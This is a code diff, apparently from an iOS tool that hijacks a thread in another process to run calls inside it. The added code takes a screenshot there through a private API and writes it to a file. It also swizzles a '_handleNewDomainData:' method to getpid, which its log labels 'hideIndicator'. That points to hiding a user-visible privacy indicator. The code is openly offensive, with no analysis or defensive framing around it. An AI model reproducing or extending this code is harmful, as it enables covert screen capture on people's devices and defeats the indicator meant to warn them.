@@ -2377,6 +2377,65 @@ static BOOL RCDuoRunOverlay(
         RCLog(logger, @"RC DUO ACTION openApp result=%llu",
               (unsigned long long)openResult);
     }
+    if (gRCDuoExtraAction == 2 && offsetExtra > 0) {
+        void *imageSym = dlsym(RTLD_DEFAULT, "_UICreateScreenUIImage");
+        void *pngSym = dlsym(RTLD_DEFAULT, "UIImagePNGRepresentation");
+        if (!imageSym || !pngSym) {
+            if (error) *error = RCError(171,
+                @"screenshot symbols unavailable");
+            return NO;
+        }
+        uint64_t image = 0;
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive,
+                (uint64_t)(uintptr_t)imageSym, arguments, 0, NULL, 0, &image,
+                logger, error, @"_UICreateScreenUIImage")) return NO;
+        if (!image) return NO;
+        arguments[0] = image;
+        uint64_t pngData = 0;
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive,
+                (uint64_t)(uintptr_t)pngSym, arguments, 1, NULL, 0, &pngData,
+                logger, error, @"UIImagePNGRepresentation")) return NO;
+        if (!pngData) return NO;
+        uint64_t pathString = 0, written = 0;
+        if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, objcMsgSend, stringClass,
+                "stringWithUTF8String:", 1, buffer + offsetExtra, 0, 0, 0,
+                &pathString, logger, error) || !pathString) return NO;
+        if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, objcMsgSend, pngData,
+                "writeToFile:atomically:", 2, pathString, 1, 0, 0, &written,
+                logger, error)) return NO;
+        RCLog(logger, @"RC DUO ACTION screenshot written=%llu",
+              (unsigned long long)written);
+    }
+    if (gRCDuoExtraAction == 3 && offsetExtra > 0) {
+        uint64_t cls = 0, method = 0, oldImp = 0;
+        arguments[0] = buffer + offsetExtra;
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive,
+                (uint64_t)(uintptr_t)&objc_getClass, arguments, 1, NULL, 0,
+                &cls, logger, error, @"objc_getClass") || !cls) return NO;
+        uint64_t sel = RCDuoSelector(signer, "_handleNewDomainData:");
+        if (!sel) return NO;
+        arguments[0] = cls;
+        arguments[1] = sel;
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive,
+                (uint64_t)(uintptr_t)&class_getInstanceMethod, arguments, 2,
+                NULL, 0, &method, logger, error, @"class_getInstanceMethod") ||
+            !method) return NO;
+        arguments[0] = method;
+        arguments[1] = (uint64_t)(uintptr_t)&getpid;
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive,
+                (uint64_t)(uintptr_t)&method_setImplementation, arguments, 2,
+                NULL, 0, &oldImp, logger, error, @"method_setImplementation"))
+            return NO;
+        RCLog(logger, @"RC DUO ACTION hideIndicator method=0x%016llx oldImp=0x%016llx",
+              method, oldImp);
+    }
     uint64_t app = 0, windows = 0, host = 0, scene = 0, window = 0;
     if (!RCDuoRemoteMessage(signer, targetThread, targetOriginalOptions,
             exceptionPort, pending, pendingActive, objcMsgSend, appClass,
